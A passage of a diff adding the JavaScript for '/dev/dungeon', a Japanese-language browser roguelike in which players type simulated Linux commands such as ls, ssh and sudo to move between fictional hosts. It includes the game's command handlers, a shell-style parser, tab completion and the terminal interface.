+    if(G.cwd===G.home&&G.home.children.length-1+a.contains.length>QUOTA){ err('tar: ディスククォータを超過しました（~ は '+QUOTA+' ファイルまで）'); E.cost=0; return fail(); }
+    detach(a); mark();
+    a.contains.forEach(c=>{ const f=spawnSpec(G.cwd,c); if(flags.includes('v')) p(f.name); });
+    ev(a.name+' を展開した。','good');
+  },
+  ssh(args){
+    let key=null, target=null;
+    for(let i=0;i<args.length;i++){ if(args[i]==='-i') key=args[++i]; else if(args[i][0]!=='-') target=args[i]; }
+    if(!target){ err('usage: ssh [-i key] <host>'); return fail(); }
+    target=target.replace(/^.*@/,'');
+    const H=G.host;
+    if(target===H.name||target==='localhost'){ err('ssh: すでに '+H.name+' にいる'); return fail(); }
+    if(!H.next){ err('ssh: ここが最深部。これより先のホストはない'); return fail(); }
+    if(target!==H.next){ err('ssh: ホスト名 '+target+' を解決できません: 名前またはサービスが不明です'); hint('次のホストは '+H.next+'。'); return fail(); }
+    let k=null;
+    if(key){
+      const r=resolve(key);
+      if(r.err){ err('Warning: Identity file '+key+' not accessible: '+EMSG[r.err]); return fail(); }
+      if(r.node.kind!=='key'||r.node.host!==target){ err(USER+'@'+target+': Permission denied (publickey).'); hint('その鍵は '+target+' のものではない。'); return fail(); }
+      k=r.node;
+    } else {
+      k=G.cwd.children.concat(G.home.children).find(c=>c.kind==='key'&&c.host===target);
+      if(!k){ err(USER+'@'+target+': Permission denied (publickey).'); hint('鍵 '+target+'.pem が今いる場所かホーム(~)に必要。手がかりは grep key /var/log/syslog'); return fail(); }
+    }
+    detach(k);
+    detach(G.home);
+    const b=G.hp; G.hp=Math.min(G.maxhp,G.hp+3);
+    genFloor(G.floor+1);
+    ev('');
+    motd().forEach(l=>E.ev.push(l));
+    if(G.hp>b) ev('ひと息ついた。HP が '+(G.hp-b)+' 回復。','good');
+    E.cost=0; E.newHost=true; mark();
+  },
+  reboot(args){
+    const f=args.includes('-f')||args.includes('--force');
+    const s=args.find(a=>/^\d+$/.test(a));
+    if(!G.over&&!f){ err('reboot: プレイ中のランは破棄される。本当にやり直すなら reboot -f'); return fail(); }
+    G.reboot=s?{seed:Number(s)>>>0}:{seed:null};
+  },
+  exit(){ err('logout: ログアウトしても現実には帰れない。あきらめるなら reboot -f'); fail(); },
+  logout(){ CMDS.exit(); },
+  sl(){ E.cost=1; ev('蒸気機関車が画面を横切っていった。ls の打ち間違いで 1 ターンを失った。','dim'); },
+  vim(){ err('vim: 起動したら二度と出られない気がしたのでやめた'); fail(); },
+  touch(){ err('touch: 読み取り専用ファイルシステムです'); fail(); },
+  curl(){ err('curl: (6) このネットワークは隔離されています'); fail(); },
+  su(){ err('su: 認証失敗'); fail(); }
+};
+['vi','nano','emacs'].forEach(n=>CMDS[n]=CMDS.vim);
+['mkdir','rmdir','ln','dd'].forEach(n=>CMDS[n]=CMDS.touch);
+['wget','ping','apt','apt-get','yum','dnf','nc','scp'].forEach(n=>CMDS[n]=CMDS.curl);
+CMDS.ll=a=>CMDS.ls(['-l'].concat(a)); CMDS.la=a=>CMDS.ls(['-a'].concat(a)); CMDS.dir=CMDS.ls;
+CMDS['.']=CMDS.sh;
+const CMDNAMES=['ls','cd','pwd','cat','ps','kill','killall','chmod','sh','mv','rm','tar','find','grep','head','tail','wc','sort','uniq','tree','ssh','sudo','file','free','status','df','history','echo','clear','man','help','hint','reboot'];
+const SUDOABLE=new Set(['kill','chmod']);
+
+function headTail(args,ctx,which){
+  let n=10; const rest=[];
+  for(let i=0;i<args.length;i++){ const a=args[i]; if(a==='-n') n=parseInt(args[++i],10); else if(/^-\d+$/.test(a)) n=parseInt(a.slice(1),10); else rest.push(a); }
+  if(isNaN(n)||n<0) n=10;
+  let lines=ctx.stdin;
+  if(rest.length){ lines=readArg(rest[0],which); if(!lines) return; }
+  if(!lines){ err('usage: '+which+' [-n N] <file>'); return fail(); }
+  (which==='head'?lines.slice(0,n):lines.slice(Math.max(0,lines.length-n))).forEach(l=>p(l));
+}
+
+/* ---------- パーサ ---------- */
+function tokenize(str){
+  const toks=[]; let cur='', q=null, had=false;
+  const flush=()=>{ if(cur!==''||had){ toks.push({v:cur}); cur=''; had=false; } };
+  for(let i=0;i<str.length;i++){
+    const ch=str[i];
+    if(q){ if(ch===q) q=null; else cur+=ch; continue; }
+    if(ch==='"'||ch==="'"){ q=ch; had=true; continue; }
+    if(ch===' '||ch==='\t'){ flush(); continue; }
+    if(ch==='|'){ flush(); if(str[i+1]==='|'){ toks.push({op:'||'}); i++; } else toks.push({op:'|'}); continue; }
+    if(ch==='&'&&str[i+1]==='&'){ flush(); toks.push({op:'&&'}); i++; continue; }
+    if(ch===';'){ flush(); toks.push({op:';'}); continue; }
+    if(ch==='>'||ch==='<'){ flush(); toks.push({op:'>'}); continue; }
+    cur+=ch;
+  }
+  flush();
+  return toks;
+}
+
+function runOne(argv,stdin){
+  let name=argv[0], args=argv.slice(1), sudo=false;
+  if(name==='sudo'){
+    if(!args.length){ err('usage: sudo <command>'); return fail(); }
+    name=args[0]; args=args.slice(1);
+    if(name==='cd'){ err('sudo: cd: コマンドが見つかりません'); hint('cd はシェルの組み込みコマンドなので sudo では動かない。鍵のかかった場所は sudo chmod +rx で開ける。'); return fail(); }
+    if(['su','-i','-s','bash','sh'].includes(name)&&!args.length){ err('sudo: root シェルは無効化されています'); return fail(); }
+    if(!SUDOABLE.has(name)) hint('sudo: '+name+' に管理者権限は不要。チケットは消費しない。');
+    else if(G.sudo<=0){ err('sudo: チケットがありません（sudo_ticket を cat すると手に入る）'); return fail(); }
+    else sudo=true;
+  }
+  if(name.includes('/')) return runScript(name,'path');
+  if(!Object.prototype.hasOwnProperty.call(CMDS,name)){
+    err('bash: '+name+': コマンドが見つかりません');
+    const near=CMDNAMES.filter(c=>c[0]===name[0]&&Math.abs(c.length-name.length)<=1).slice(0,3);
+    hint(near.length?'もしかして: '+near.join(' / '):'help でコマンド一覧。');
+    return fail();
+  }
+  CMDS[name](args,{stdin,sudo});
+}
+
+function exec(line){
+  line=line.trim();
+  const res={lines:[],clear:false,reboot:null,hit:false};
+  if(!line) return res;
+  G.history.push(line);
+  const toks=tokenize(line);
+  if(G.over&&!(toks[0]&&toks[0].v==='reboot')){ res.lines.push([['セッションは終了している。reboot で新しいランを始める。','dim']]); return res; }
+  if(toks.some(t=>t.op==='>'||t.op==='||')){ res.lines.push([['bash: リダイレクトと || は未対応',''] ]); return res; }
+  G.tut.prog=false; let anyFail=false;
+  // ; と && で区切る
+  const groups=[[]]; const joins=[];
+  toks.forEach(t=>{ if(t.op===';'||t.op==='&&'){ joins.push(t.op); groups.push([]); } else groups[groups.length-1].push(t); });
+  for(let gi=0;gi<groups.length;gi++){
+    const stages=[[]];
+    groups[gi].forEach(t=>{ if(t.op==='|') stages.push([]); else stages[stages.length-1].push(t.v); });
+    if(stages.some(s=>!s.length)){ if(groups[gi].length) res.lines.push([['bash: 構文エラー: 予期しないトークンです','']]); continue; }
+    E={out:[],err:[],ev:[],cost:0,fail:false,clear:false,hit:false,win:false,tickets:[],newHost:false};
+    let stdin=null;
+    stages.forEach((argv,si)=>{
+      if(si>0){ stdin=E.out.map(plain); E.out=[]; }
+      runOne(argv,stdin);
+    });
+    if(!G.tut.know&&(E.sawKey||E.out.some(l=>/key for /.test(plain(l))))){ G.tut.know=true; mark(); }
+    if(E.fail) anyFail=true;
+    // 読み取りの副作用
+    E.tickets.forEach(t=>{ if(t.parent&&t.parent.children.includes(t)){ detach(t); G.sudo++; ev('sudo チケットを読み取った。（sudo '+G.sudo+' 枚）','good'); } });
+    if(E.win&&!G.over){
+      G.over=true; G.won=true;
+      ev('');
+      ev('rootkit は消え、サーバー群は静けさを取り戻した。','good');
+      ev('== CLEAR ==  '+G.turns+' ターン / 撃破 '+G.kills+' / Lv '+G.lv+' / seed '+G.seed,'good');
+      ev('reboot でもう一度潜る。','dim');
+    }
+    if(!G.over&&!E.newHost) for(let i=0;i<E.cost&&!G.over;i++) enemyTurn();
+    if(E.clear){ res.clear=true; res.lines=[]; }
+    res.lines.push(...E.err,...E.out,...E.ev);
+    if(E.hit) res.hit=true;
+    const failed=E.fail;
+    if(G.reboot){ res.reboot=G.reboot; break; }
+    if(G.over) break;
+    if(failed&&joins[gi]==='&&') break;
+  }
+  if(!G.over&&!res.reboot&&!['help','man','hint','clear','reboot'].includes(toks[0]&&toks[0].v)){
+    if(!G.tut.prog) G.tut.stall+=anyFail?2:1;
+    const want=G.tut.off?0:G.tut.stall>=STALL2?2:G.tut.stall>=STALL1?1:0;
+    if(want>G.tut.level){ G.tut.level=want; res.lines.push(hintSegs(want)); }
+  }
+  return res;
+}
+
+/* ---------- Tab 補完 ---------- */
+function complete(line){
+  const m=line.match(/^([\s\S]*?)([^\s|;&]*)$/);
+  const head=m[1], tok=m[2];
+  const words=head.split(/\||;|&&/).pop().trim().split(/\s+/).filter(Boolean);
+  let cmd=words[0], cmdPos=words.length===0;
+  if(cmd==='sudo'){ cmd=words[1]; cmdPos=words.length===1; }
+  let c=[];
+  if(tok==='~') c=['~/'];
+  else if(cmdPos&&!tok.includes('/')) c=CMDNAMES.filter(x=>x.startsWith(tok)).map(x=>x+' ');
+  else if(cmd==='kill'&&!tok.startsWith('-')) c=here().filter(x=>!x.hidden&&String(x.pid).startsWith(tok)).map(x=>x.pid+' ');
+  else if(cmd==='killall'||cmd==='pkill') c=[...new Set(here().filter(x=>!x.hidden&&x.name.startsWith(tok)).map(x=>x.name+' '))];
+  else if(cmd==='ssh'&&!tok.startsWith('-')&&words[words.length-1]!=='-i') c=G.host.next&&G.host.next.startsWith(tok)?[G.host.next+' ']:[];
+  else if(cmd==='man') c=CMDNAMES.filter(x=>x.startsWith(tok)).map(x=>x+' ');
+  else {
+    const i=tok.lastIndexOf('/'), dpart=i>=0?tok.slice(0,i+1):'', base=i>=0?tok.slice(i+1):tok;
+    const r=dpart?resolve(dpart):{node:G.cwd};
+    const d=r.node;
+    if(d&&d.type==='dir'&&!d.locked&&!d.virtual)
+      c=d.children.filter(x=>x.name.startsWith(base)&&(base[0]==='.'||x.name[0]!=='.')).map(x=>dpart+x.name+(x.type==='dir'?'/':' '));
+  }
+  if(!c.length) return {line,options:[]};
+  if(c.length===1) return {line:head+c[0],options:[]};
+  let l=c[0]; c.forEach(x=>{ while(!x.startsWith(l)) l=l.slice(0,-1); });
+  return {line:head+(l.length>tok.length?l:tok),options:c.map(x=>x.trim().split('/').filter(Boolean).pop()+(x.endsWith('/')?'/':''))};
+}
+
+/* ---------- 起動 ---------- */
+G.home=mkdir(null,USER); G.home.visited=true;
+G.pid=newPid();
+makeScript(G.home,'potion',true);
+genFloor(1);
+
+function intro(){
+  return [
+    [['/dev/dungeon','banner']],
+    [['Linux コマンドで潜るローグライク','sub']],
+    [['','']],
+    [['ディレクトリが部屋、プロセスが敵、スクリプトが道具。','']],
+    [['5 台のホストを ssh で渡り、最深部の /root/flag.txt を読め。倒れたら最初から。','']],
+    [['まずは ',''],['ls','c-exec'],[' と ',''],['cat README','c-exec'],['。一覧は ',''],['help','c-exec'],['。手が止まるとヒントが出る（自分で呼ぶなら ',''],['hint','c-exec'],['）。','']],
+    [['','']]
+  ].concat(motd());
+}
+function status(){
+  return {user:USER,host:G.host.name,floor:G.floor,floors:FLOORS,hp:G.hp,maxhp:G.maxhp,atk:G.atk,lv:G.lv,sudo:G.sudo,shield:G.shield,
+          turns:G.turns,kills:G.kills,cwd:disp(G.cwd),over:G.over,won:G.won,seed:G.seed,next:G.host.next,oomIn:G.host.oom?0:G.host.oomAt-G.host.turns};
+}
+return {exec,complete,status,intro,idle,_G:G};
+}
+</script>
+
+<script>
+/* ============================================================
+   端末 UI
+   ============================================================ */
+(function(){
+'use strict';
+const $=id=>document.getElementById(id);
+const screen=$('screen'), out=$('out'), cmd=$('cmd'), ps1=$('ps1'), statusEl=$('status'), seedEl=$('seed');
+let game=null, seed=0, log=[], hist=[], hi=0, draft='';
+
+function newSeed(){ return (Math.random()*4294967296)>>>0; }
+function el(tag,cls,text){ const e=document.createElement(tag); if(cls) e.className=cls; if(text!==undefined) e.textContent=text; return e; }
+function printLine(segs){
+  const d=el('div','ln');
+  segs.forEach(s=>{ if(s[1]==='banner'||s[1]==='sub'){ d.classList.add(s[1]); } const sp=el('span',s[1]&&s[1]!=='banner'&&s[1]!=='sub'?s[1]:'',s[0]); d.appendChild(sp); });
+  out.appendChild(d);
+}
+function promptSegs(){
+  const s=game.status();
+  return [[s.user+'@'+s.host,'ps-user'],[':',''],[s.cwd,'ps-path'],['$ ','']];
+}
+function renderPrompt(){
+  ps1.textContent='';
+  promptSegs().forEach(s=>ps1.appendChild(el('span',s[1],s[0])));
+}
+function renderStatus(){
+  const s=game.status();
+  statusEl.textContent='';
+  statusEl.appendChild(el('span','host',s.floor+'F '+s.host));
+  const hp=el('span','cell'); hp.appendChild(el('span','k','HP'));
+  const cells=10, on=Math.max(s.hp>0?1:0,Math.round(s.hp/s.maxhp*cells));
+  const bar=el('span','hpbar'+(s.hp/s.maxhp<=0.3?' low':s.hp/s.maxhp<=0.6?' mid':''));
+  bar.appendChild(el('span','on','█'.repeat(on))); bar.appendChild(el('span','off','█'.repeat(cells-on)));
+  hp.appendChild(bar); hp.appendChild(document.createTextNode(s.hp+'/'+s.maxhp));
+  statusEl.appendChild(hp);
+  const add=(k,v,cls)=>{ const c=el('span','cell'+(cls?' '+cls:'')); c.appendChild(el('span','k',k)); c.appendChild(document.createTextNode(v)); statusEl.appendChild(c); };
+  add('ATK',s.atk); add('Lv',s.lv); add('sudo',s.sudo);
+  if(s.shield>0) add('FW',s.shield,'good');
+  if(!s.over&&s.oomIn>0&&s.oomIn<=12) add('OOM まで',s.oomIn,'warn');
+  const r=el('span','cell right',s.over?(s.won?'CLEAR':'GAME OVER')+' · reboot で再開':s.turns+' ターン'+(s.next?' · 次 '+s.next:' · 最深部'));
+  statusEl.appendChild(r);
+  seedEl.textContent='seed '+s.seed;
+  document.title='/dev/dungeon';
+}
+function scrollEnd(){ screen.scrollTop=screen.scrollHeight; }
+function flash(){ screen.classList.remove('hit'); void screen.offsetWidth; screen.classList.add('hit'); }
+
+function saveBest(){
+  const s=game.status(); if(!s.over) return null;
+  try{
+    const b=JSON.parse(localStorage.getItem('devdungeon.best')||'{}');
+    const nb={floor:Math.max(b.floor||0,s.floor),wins:(b.wins||0)+(s.won?1:0)};
+    localStorage.setItem('devdungeon.best',JSON.stringify(nb));
+    return nb;
+  }catch(e){ return null; }
+}
+
+let idleT=null;
+function armIdle(){   // 60秒入力がなければヒントを1段階出す
+  clearTimeout(idleT);
+  idleT=setTimeout(()=>{
+    if(document.visibilityState==='visible'&&game){ const l=game.idle(); if(l){ printLine(l); scrollEnd(); } }
+    armIdle();
+  },60000);
+}
+
+function boot(s,replay){
+  seed=(s===null||s===undefined)?newSeed():s>>>0;
+  game=createGame(seed);
+  log=[]; out.textContent='';
+  game.intro().forEach(printLine);
+  renderPrompt(); renderStatus();
+  (replay||[]).forEach(c=>submit(c,true));
+  scrollEnd(); armIdle();
+}
+
+function submit(text,quiet){
+  const wasOver=game.status().over;
+  const echo=promptSegs().concat([[text,'']]);
+  printLine(echo);
+  if(text.trim()){ log.push(text); if(hist[hist.length-1]!==text) hist.push(text); }
+  hi=hist.length; draft='';
+  const res=game.exec(text);
+  if(res.clear) out.textContent='';
+  res.lines.forEach(printLine);
+  if(res.reboot){ boot(res.reboot.seed); return; }
+  if(res.hit&&!quiet) flash();
+  if(!wasOver&&game.status().over&&!quiet){
+    const b=saveBest();
+    if(b) printLine([['これまでの最高到達 '+b.floor+'F / クリア '+b.wins+' 回','dim']]);
+  }
+  renderPrompt(); renderStatus();
+  if(!quiet) scrollEnd();
+}
+
+function doTab(){
+  const r=game.complete(cmd.value);
+  if(r.options.length&&r.line===cmd.value){
+    printLine(promptSegs().concat([[cmd.value,'']]));
+    printLine([[r.options.join('  '),'dim']]);
+    scrollEnd();
+  }
+  cmd.value=r.line;
+}
+function histMove(d){
+  if(!hist.length) return;
+  if(hi===hist.length) draft=cmd.value;
+  hi=Math.max(0,Math.min(hist.length,hi+d));
+  cmd.value=hi===hist.length?draft:hist[hi];
+  requestAnimationFrame(()=>cmd.setSelectionRange(cmd.value.length,cmd.value.length));
+}
+
+cmd.addEventListener('keydown',e=>{
+  armIdle();
+  if(e.isComposing||e.keyCode===229) return;
+  if(e.key==='Enter'){ e.preventDefault(); const v=cmd.value; cmd.value=''; submit(v); }
+  else if(e.key==='Tab'){ e.preventDefault(); doTab(); }
+  else if(e.key==='ArrowUp'){ e.preventDefault(); histMove(-1); }
+  else if(e.key==='ArrowDown'){ e.preventDefault(); histMove(1); }
+  else if(e.ctrlKey&&(e.key==='l'||e.key==='L')){ e.preventDefault(); out.textContent=''; }
+  else if(e.ctrlKey&&(e.key==='c'||e.key==='C')&&cmd.selectionStart===cmd.selectionEnd){ e.preventDefault(); printLine(promptSegs().concat([[cmd.value+'^C','']])); cmd.value=''; scrollEnd(); }
+  else if(e.ctrlKey&&(e.key==='u'||e.key==='U')){ e.preventDefault(); cmd.value=''; }
+});
+screen.addEventListener('click',()=>{ const sel=window.getSelection(); if(!sel||sel.isCollapsed) cmd.focus(); });
+$('keys').addEventListener('click',e=>{
+  const b=e.target.closest('button'); if(!b) return;
+  if(b.dataset.k==='tab') doTab();
+  else if(b.dataset.k==='up') histMove(-1);
+  else if(b.dataset.k==='down') histMove(1);
+  else if(b.dataset.c){ const s=cmd.selectionStart??cmd.value.length, t=cmd.selectionEnd??s; cmd.value=cmd.value.slice(0,s)+b.dataset.c+cmd.value.slice(t); cmd.setSelectionRange(s+1,s+1); }
+  cmd.focus();
+});
+
+function start(data){
+  if(data&&typeof data.seed==='number') boot(data.seed,Array.isArray(data.log)?data.log:[]);
+  else boot(null);
+  cmd.focus();
+}
+const hot=window.claude&&window.claude.hot;
+if(hot&&hot.snapshot) hot.snapshot(()=>({seed,log:log.slice()}));
+if(hot&&hot.ready) hot.ready(start); else start((hot&&hot.data)||{});
+})();
+</script>
+</body>
+</html>
